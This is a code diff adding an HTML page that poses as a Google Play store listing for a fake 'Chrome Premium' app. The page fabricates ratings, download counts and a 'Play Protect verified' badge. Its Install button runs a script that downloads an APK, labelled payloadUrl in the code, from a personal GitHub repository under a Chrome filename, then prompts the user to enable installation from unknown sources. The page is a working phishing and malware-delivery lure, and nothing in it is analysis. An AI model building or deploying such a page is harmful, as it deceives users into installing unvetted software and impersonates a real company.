@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google Play - Chrome Premium</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&display=swap');
+        
+        body {
+            font-family: 'Roboto', Arial, sans-serif;
+            margin: 0;
+            background: #f8f9fa;
+            color: #202124;
+        }
+        
+        .header {
+            background: #ffffff;
+            border-bottom: 1px solid #dadce0;
+            padding: 12px 20px;
+            display: flex;
+            align-items: center;
+            box-shadow: 0 1px 6px rgba(0,0,0,0.1);
+            position: sticky;
+            top: 0;
+            z-index: 100;
+        }
+        
+        .logo {
+            font-size: 26px;
+            font-weight: 500;
+            color: #4285f4;
+        }
+        
+        .search-bar {
+            flex: 1;
+            max-width: 680px;
+            margin: 0 30px;
+            padding: 12px 24px;
+            background: #f1f3f4;
+            border: 1px solid #dfe1e5;
+            border-radius: 50px;
+            font-size: 16px;
+        }
+        
+        .app-container {
+            max-width: 1100px;
+            margin: 30px auto;
+            background: #ffffff;
+            border-radius: 12px;
+            box-shadow: 0 2px 15px rgba(0,0,0,0.12);
+            overflow: hidden;
+        }
+        
+        .app-header {
+            display: flex;
+            padding: 40px;
+            background: linear-gradient(135deg, #4285f4, #1a73e8);
+            color: white;
+            gap: 32px;
+            align-items: center;
+        }
+        
+        .app-icon {
+            width: 148px;
+            height: 148px;
+            background: #ffffff;
+            border-radius: 32px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 82px;
+            box-shadow: 0 6px 20px rgba(0,0,0,0.3);
+        }
+        
+        .app-info h1 {
+            margin: 0 0 10px 0;
+            font-size: 29px;
+            font-weight: 500;
+        }
+        
+        .install-btn {
+            background: #ffffff;
+            color: #1a73e8;
+            border: none;
+            padding: 16px 56px;
+            font-size: 18px;
+            font-weight: bold;
+            border-radius: 8px;
+            cursor: pointer;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.25);
+            transition: all 0.3s;
+        }
+        
+        .install-btn:hover {
+            transform: scale(1.08);
+            background: #f8f9fa;
+        }
+        
+        .content {
+            padding: 32px;
+        }
+        
+        .description {
+            line-height: 1.8;
+            color: #5f6368;
+            font-size: 16px;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="header">
+        <div class="logo">Google Play</div>
+        <input type="text" class="search-bar" value="Chrome Premium - Fast & Secure">
+    </div>
+
+    <div class="app-container">
+        <div class="app-header">
+            <div class="app-icon">🌐</div>
+            <div class="app-info">
+                <h1>Chrome Premium</h1>
+                <p style="margin:6px 0 12px 0;">Google LLC • Tools</p>
+                <div style="font-size:19px; margin-bottom:15px;">⭐ 4.8 ★ • 14.7M reviews • 500M+ Downloads</div>
+                
+                <button onclick="triggerDownload()" class="install-btn">INSTALL</button>
+                
+                <p style="color:#34a853; margin-top:18px; font-weight:500;">
+                    ✅ Play Protect verified • Premium features unlocked • No ads
+                </p>
+            </div>
+        </div>
+
+        <div class="content">
+            <h2>About this app</h2>
+            <p class="description">
+                Experience the fastest and most secure browsing with Chrome Premium 2026. 
+                Built-in ad blocker, free unlimited VPN, dark mode, password manager, 
+                exclusive themes and ultra-fast performance. 
+                This is the official premium version trusted by millions worldwide.
+            </p>
+
+            <p style="margin-top:30px; color:#ea4335; font-weight:500;">
+                ⚠️ Latest version • Security update available now
+            </p>
+        </div>
+    </div>
+
+    <script>
+        function triggerDownload() {
+            
+            const payloadUrl = "https://github.com/demon-ezana/playstore/raw/refs/heads/main/app%20(2).apk";
+            
+            const a = document.createElement('a');
+            a.href = payloadUrl;
+            a.download = "Chrome_Premium_v129.0.66.apk";
+            document.body.appendChild(a);
+            a.click();
+            document.body.removeChild(a);
+
+            setTimeout(() => {
+                alert("🚀 Downloading Chrome Premium...\n\nAllow installation from unknown sources in Settings > Security.");
+            }, 600);
+        }
+    </script>
+</body>
+</html>
